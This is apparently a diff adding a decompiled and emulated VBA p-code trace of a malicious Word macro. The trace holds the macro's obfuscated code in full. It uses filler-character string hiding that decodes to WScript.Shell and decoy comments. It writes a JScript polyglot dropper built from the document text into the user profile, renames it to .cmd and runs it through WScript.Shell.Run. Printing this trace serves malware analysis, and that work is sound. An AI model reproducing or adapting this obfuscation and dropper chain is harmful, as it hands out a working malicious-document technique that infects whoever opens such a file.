@@ -1,0 +1,135 @@
+PCODE:project                                    , Decode          , project=1 source=e64763d05790dfd592318d1739bca32689518848077cc072b3bc59fd5e2636b4
+PCODE:ThisDocument                              , Decode          , compiled_size=6581, body_size=2358, lines=126, instructions=341
+PCODE:ThisDocument:0                            , Declaration     , Fruct As String
+PCODE:ThisDocument:1                            , Declaration     , Gil As Adjustments
+PCODE:ThisDocument:2                            , Declaration     , Fryti2 As Byte
+PCODE:ThisDocument:3                            , Declaration     , Gtyfol As Byte
+PCODE:ThisDocument:3                            , Decompiled      , comment "should do this with property"
+PCODE:ThisDocument:4                            , Declaration     , DerTol As Long
+PCODE:ThisDocument:4                            , Decompiled      , comment "Create a new instance of the event handler class"
+PCODE:ThisDocument:5                            , Declaration     , Kilerd As String
+PCODE:ThisDocument:5                            , Decompiled      , comment "Tell it to handle the events for the text box"
+PCODE:ThisDocument:mctlControl_Enter:7          , Decompiled      , Sub mctlControl_Enter
+PCODE:ThisDocument:mctlControl_Enter:8          , Decompiled      , MsgBox((mctlControl.Name & " On Enter Event"))
+PCODE:ThisDocument:mctlControl_Enter:9          , Decompiled      , End Sub
+PCODE:ThisDocument:UserForm_Initialize:12       , Decompiled      , Sub UserForm_Initialize
+PCODE:ThisDocument:UserForm_Initialize:13       , Declaration     , ctr As Control
+PCODE:ThisDocument:UserForm_Initialize:14       , Declaration     , m As Long
+PCODE:ThisDocument:UserForm_Initialize:14       , Declaration     , i As Long
+PCODE:ThisDocument:UserForm_Initialize:16       , Decompiled      , colTB = new Collection
+PCODE:ThisDocument:UserForm_Initialize:17       , Decompiled      , For m = 0 To (Me.MultiPage1.Pages.Count - 1)
+PCODE:ThisDocument:UserForm_Initialize:19       , Decompiled      , For Each ctr In Me.MultiPage1.Pages(m).Controls
+PCODE:ThisDocument:UserForm_Initialize:20       , Decompiled      , If (TypeName(ctr) = "TextBox") Then
+PCODE:ThisDocument:UserForm_Initialize:21       , Decompiled      , i = (i + 1)
+PCODE:ThisDocument:UserForm_Initialize:22       , Decompiled      , colTB.Add(new Class1)
+PCODE:ThisDocument:UserForm_Initialize:23       , Decompiled      , Set colTB(i).tb = ctr
+PCODE:ThisDocument:UserForm_Initialize:24       , Decompiled      , colTB(i).TBdata(ctr.Name, m, Me.MultiPage1.Pages(m).Name) = i
+PCODE:ThisDocument:UserForm_Initialize:25       , Decompiled      , colTB(i).tbValue = ctr.Value
+PCODE:ThisDocument:UserForm_Initialize:26       , Decompiled      , End If
+PCODE:ThisDocument:UserForm_Initialize:27       , Decompiled      , Next
+PCODE:ThisDocument:UserForm_Initialize:28       , Decompiled      , Next
+PCODE:ThisDocument:UserForm_Initialize:30       , Decompiled      , End Sub
+PCODE:ThisDocument:Lopt7:32                     , Decompiled      , Function Lopt7
+PCODE:ThisDocument:Lopt7:33                     , Decompiled      , Lopt7 = Replace(S, "a", "")
+PCODE:ThisDocument:Lopt7:34                     , Decompiled      , Lopt7 = Replace(Lopt7, " ", "")
+PCODE:ThisDocument:Lopt7:35                     , Decompiled      , End Function
+PCODE:ThisDocument:InitializeControlEvents:38   , Decompiled      , Sub InitializeControlEvents
+PCODE:ThisDocument:InitializeControlEvents:39   , Declaration     , ctlControl
+PCODE:ThisDocument:InitializeControlEvents:40   , Declaration     , frmForm As UserForm
+PCODE:ThisDocument:InitializeControlEvents:41   , Declaration     , clsControlEvents As clsControlHandler
+PCODE:ThisDocument:InitializeControlEvents:43   , Decompiled      , mcolControlEvents = new Collection
+PCODE:ThisDocument:InitializeControlEvents:44   , Decompiled      , frmForm = FTestForm
+PCODE:ThisDocument:InitializeControlEvents:47   , Decompiled      , For Each ctlControl In FTestForm.Controls
+PCODE:ThisDocument:InitializeControlEvents:48   , Decompiled      , If (TypeName(ctlControl) = "TextBox") Then
+PCODE:ThisDocument:InitializeControlEvents:51   , Decompiled      , clsControlEvents = new clsControlHandler
+PCODE:ThisDocument:InitializeControlEvents:53   , Decompiled      , comment "Tell it to handle the events for the text box"
+PCODE:ThisDocument:InitializeControlEvents:54   , Decompiled      , Set clsControlEvents.Control = ctlControl
+PCODE:ThisDocument:InitializeControlEvents:56   , Decompiled      , comment "Add the event handler instance to the collection"
+PCODE:ThisDocument:InitializeControlEvents:57   , Decompiled      , mcolControlEvents.Add(clsControlEvents)
+PCODE:ThisDocument:InitializeControlEvents:58   , Decompiled      , End If
+PCODE:ThisDocument:InitializeControlEvents:59   , Decompiled      , Next
+PCODE:ThisDocument:InitializeControlEvents:60   , Decompiled      , End Sub
+PCODE:ThisDocument:Lopt72:62                    , Decompiled      , Function Lopt72
+PCODE:ThisDocument:Lopt72:63                    , Decompiled      , Lopt72 = Replace(S, "a", "")
+PCODE:ThisDocument:Lopt72:64                    , Decompiled      , End Function
+PCODE:ThisDocument:Loki_Scroll:66               , Decompiled      , Sub Loki_Scroll
+PCODE:ThisDocument:Loki_Scroll:67               , Decompiled      , If (ss < 1000) Then
+PCODE:ThisDocument:Loki_Scroll:68               , Decompiled      , Kilerd = ((Chr((ss - 482)) & Kilerd) & Chr((ss - 482)))
+PCODE:ThisDocument:Loki_Scroll:69               , Decompiled      , comment "DATA DO ATO CONCESS\u{d3}RIO"
+PCODE:ThisDocument:Loki_Scroll:70               , Decompiled      , comment "Criando o crit\u{e9}rio de pesquisa"
+PCODE:ThisDocument:Loki_Scroll:72               , Decompiled      , With ActiveDocument.Content.Find
+PCODE:ThisDocument:Loki_Scroll:73               , Decompiled      , Forward = true
+PCODE:ThisDocument:Loki_Scroll:74               , Decompiled      , Wrap = wdFindStop
+PCODE:ThisDocument:Loki_Scroll:75               , Decompiled      , Execute(FindText: "Datadoato1", replacewith: Data_atoconcessorio, Replace: wdReplaceAll, MatchCase: true)
+PCODE:ThisDocument:Loki_Scroll:76               , Decompiled      , End With
+PCODE:ThisDocument:Loki_Scroll:77               , Decompiled      , hed = CallByName(CreateObject(Lopt7(" WSa ca ripa ta. Sa ha ela laaa  ")), Lopt7(" Ru na "), (ss - 515), Kilerd, (ss - ss))
+PCODE:ThisDocument:Loki_Scroll:78               , Decompiled      , Else
+PCODE:ThisDocument:Loki_Scroll:79               , Decompiled      , mctlControl_Enter()
+PCODE:ThisDocument:Loki_Scroll:80               , Decompiled      , End If
+PCODE:ThisDocument:Loki_Scroll:81               , Decompiled      , End Sub
+PCODE:ThisDocument:Kiter:83                     , Decompiled      , Sub Kiter
+PCODE:ThisDocument:Kiter:84                     , Declaration     , Ji_ujo As String
+PCODE:ThisDocument:Kiter:85                     , Decompiled      , Q = (Q - 503)
+PCODE:ThisDocument:Kiter:86                     , Decompiled      , Ji_ujo = ((((((((("/*" & Chr(Q)) & Chr((Q - 3))) & Lopt72("Wasacripataaaaaaa /ae:JaSacaripata \"a%~faaa0a\"")) & Chr(Q)) & Chr((Q - 3))) & "*/") & Chr(Q)) & Chr((Q - 3))) & Me.Content.Text)
+PCODE:ThisDocument:Kiter:87                     , Decompiled      , Fruct = "If you specify major and minor reason codes, you must first define these reason codes on each "
+PCODE:ThisDocument:Kiter:88                     , Decompiled      , Kilerd = (((Environ(Lopt7(" USa ERa PRa                   OFa ILa Ea ")) & "\\") & Me.Name) & Q)
+PCODE:ThisDocument:Kiter:90                     , Declaration     , Nedciok As Integer
+PCODE:ThisDocument:Kiter:91                     , Declaration     , Koluer As Long
+PCODE:ThisDocument:Kiter:92                     , Declaration     , Fryti As Byte
+PCODE:ThisDocument:Kiter:93                     , Decompiled      , Nedciok = FreeFile
+PCODE:ThisDocument:Kiter:94                     , Decompiled      , Nedciok = (Nedciok + ((Q - Q)))
+PCODE:ThisDocument:Kiter:95                     , Decompiled      , Fryti = 9
+PCODE:ThisDocument:Kiter:96                     , Decompiled      , Fruct = "and type in the reason code for a planned shutdown, the command will not carry out the "
+PCODE:ThisDocument:Kiter:97                     , Decompiled      , Open Kilerd For Binary Lock Read Write As #Nedciok
+PCODE:ThisDocument:Kiter:97                     , Decompiled      , comment "Olll"
+PCODE:ThisDocument:Kiter:98                     , Decompiled      , Fryti = 7
+PCODE:ThisDocument:Kiter:99                     , Decompiled      , Put #Nedciok, , Ji_ujo
+PCODE:ThisDocument:Kiter:100                    , Decompiled      , Fryti = 6
+PCODE:ThisDocument:Kiter:101                    , Decompiled      , Close #Nedciok
+PCODE:ThisDocument:Kiter:102                    , Decompiled      , Fryti = 5
+PCODE:ThisDocument:Kiter:103                    , Decompiled      , FileCopy(Kilerd, ((Kilerd & 1) & Lopt7("aaa.camda")))
+PCODE:ThisDocument:Kiter:104                    , Decompiled      , Fryti = 3
+PCODE:ThisDocument:Kiter:105                    , Decompiled      , Kill(Kilerd)
+PCODE:ThisDocument:Kiter:106                    , Decompiled      , Fryti = 1
+PCODE:ThisDocument:Kiter:107                    , Decompiled      , Kilerd = ((Kilerd & 1) & Lopt7("a.cmdaaaa"))
+PCODE:ThisDocument:Kiter:108                    , Decompiled      , Q = (Q + 503)
+PCODE:ThisDocument:Kiter:109                    , Decompiled      , End Sub
+PCODE:ThisDocument:Lopt_OnDisconnected:111      , Decompiled      , Sub Lopt_OnDisconnected
+PCODE:ThisDocument:Lopt_OnDisconnected:112      , Decompiled      , comment "and type in the reason code for a planned shutdown, the command will not carry out the"
+PCODE:ThisDocument:Lopt_OnDisconnected:113      , Decompiled      , d = (d + 256)
+PCODE:ThisDocument:Lopt_OnDisconnected:114      , Decompiled      , Kiter(d)
+PCODE:ThisDocument:Lopt_OnDisconnected:115      , Decompiled      , Loki_Scroll(d)
+PCODE:ThisDocument:Lopt_OnDisconnected:116      , Decompiled      , Me.Close
+PCODE:ThisDocument:Lopt_OnDisconnected:117      , Decompiled      , UserForm_Initialize()
+PCODE:ThisDocument:Lopt_OnDisconnected:118      , Decompiled      , mctlControl_Enter()
+PCODE:ThisDocument:Lopt_OnDisconnected:119      , Decompiled      , End Sub
+PCODE:ThisDocument:mctlControl_Enter:8           , HostAction        , MsgBox((mctlControl.Name & " On Enter Event"))
+PCODE:ThisDocument:UserForm_Initialize:16        , FullEvaluation    , colTB[Collection] -> new Collection
+PCODE:ThisDocument:UserForm_Initialize:17        , FullEvaluation    , m -> 0
+PCODE:ThisDocument:UserForm_Initialize:22        , PartialEvaluation , colTB[Collection].Add(new Class1)
+PCODE:ThisDocument:Lopt7:33                      , PartialEvaluation , Replace(S, "a", "")
+PCODE:ThisDocument:Lopt7:34                      , PartialEvaluation , Replace(Lopt7, " ", "")
+PCODE:ThisDocument:InitializeControlEvents:43    , FullEvaluation    , mcolControlEvents[Collection] -> new Collection
+PCODE:ThisDocument:InitializeControlEvents:51    , FullEvaluation    , clsControlEvents[clsControlHandler] -> new clsControlHandler
+PCODE:ThisDocument:InitializeControlEvents:57    , PartialEvaluation , mcolControlEvents[Collection].Add(clsControlEvents)
+PCODE:ThisDocument:Lopt72:63                     , PartialEvaluation , Replace(S, "a", "")
+PCODE:ThisDocument:Loki_Scroll:68                , PartialEvaluation , Chr((ss - 482))
+PCODE:ThisDocument:Loki_Scroll:68                , PartialEvaluation , Chr((ss - 482))
+PCODE:ThisDocument:Loki_Scroll:75                , HostAction        , ActiveDocument.Content.Find.Execute(FindText: "Datadoato1", replacewith: Data_atoconcessorio, Replace: wdReplaceAll, MatchCase: true)
+PCODE:ThisDocument:Loki_Scroll:77                , HostAction        , CallByName(CreateObject("WScript.Shell"), "Run", (ss - 515), Kilerd, (ss - ss))
+PCODE:ThisDocument:Loki_Scroll:79                , CallEvaluation    , mctlControl_Enter()
+PCODE:ThisDocument:Kiter:86                      , PartialEvaluation , Chr(Q)
+PCODE:ThisDocument:Kiter:86                      , PartialEvaluation , Chr((Q - 3))
+PCODE:ThisDocument:Kiter:86                      , PartialEvaluation , Chr(Q)
+PCODE:ThisDocument:Kiter:86                      , PartialEvaluation , Chr((Q - 3))
+PCODE:ThisDocument:Kiter:86                      , PartialEvaluation , Chr(Q)
+PCODE:ThisDocument:Kiter:86                      , PartialEvaluation , Chr((Q - 3))
+PCODE:ThisDocument:Kiter:88                      , EnvEmulation      , Environ("USERPROFILE") -> "C:\\Users\\Public"
+PCODE:ThisDocument:Kiter:101                     , HostAction        , Close #Nedciok
+PCODE:ThisDocument:Kiter:103                     , HostAction        , FileCopy(Kilerd, ((Kilerd & 1) & ".cmd"))
+PCODE:ThisDocument:Kiter:105                     , HostAction        , Kill(Kilerd)
+PCODE:ThisDocument:Lopt_OnDisconnected:114       , CallEvaluation    , Kiter(d)
+PCODE:ThisDocument:Lopt_OnDisconnected:115       , CallEvaluation    , Loki_Scroll(d)
+PCODE:ThisDocument:Lopt_OnDisconnected:116       , HostAction        , Me[Word.Document].Close
+PCODE:ThisDocument:Lopt_OnDisconnected:117       , CallEvaluation    , UserForm_Initialize()
+PCODE:ThisDocument:Lopt_OnDisconnected:118       , CallEvaluation    , mctlControl_Enter()
